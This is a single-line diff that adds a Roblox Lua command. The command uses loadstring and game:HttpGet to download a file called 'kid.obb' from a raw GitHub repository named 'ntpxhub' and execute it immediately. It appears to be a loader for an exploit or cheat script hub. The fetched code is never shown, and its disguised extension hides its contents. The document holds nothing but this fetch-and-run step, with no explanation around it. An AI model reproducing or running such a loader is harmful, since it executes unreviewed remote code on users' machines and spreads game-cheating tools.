@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/bephat2k12/ntpxhub/refs/heads/main/kid.obb"))()
